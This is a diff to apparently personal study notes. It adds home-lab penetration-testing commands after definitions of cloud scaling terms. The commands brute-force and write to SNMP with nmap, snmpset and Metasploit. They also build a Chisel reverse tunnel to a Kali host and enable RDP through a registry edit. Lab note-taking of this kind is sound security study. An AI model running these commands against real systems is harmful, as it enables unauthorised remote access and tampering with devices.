@@ -31,3 +31,23 @@
 - Container: runs your application continuously on an infrastructure you manage.
 - Vertical Scaling: Upgrading the resources, the process of increasing the capacity of an existing resource, such as a virtual machine (VM) or , by adding more power to it.
 - Horizontal Scaling: the process of adding more machines or instances to your infrastructure to handle increased traffic or workloads.
+
+```
+SNMP
+Win7 Control Panel>On WMI SNMP provider under SNMP, run(services.msc)>add community strings public,private
+Kali nmap -sV -p161-162 -sU <windows_IP>
+nmap --script=snmp-brute.nse <Windows_IP> -p161 -sU 
+snmpcheck -c private <windows_IP>
+snmpset -v1 -c private <windows_IP> 1.3.6.1.2.1.1.5.0 s "r2" 
+msfconsole>search snmp login> use 4> set RHOSTS <windows_IP>> set PASSWORD public> run
+```
+
+```
+HTTP Tunneling
+Install Chisel on Kali, Windows
+kali:chisel server -p 9090 --reverse
+windows:.\chisel.exe client <Kali_IP>:9090 R:3389:127.0.0.1:3389
+Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
+Kali:sudo apt install remmina
+Add new connection profile on Remmina and connect.
+```
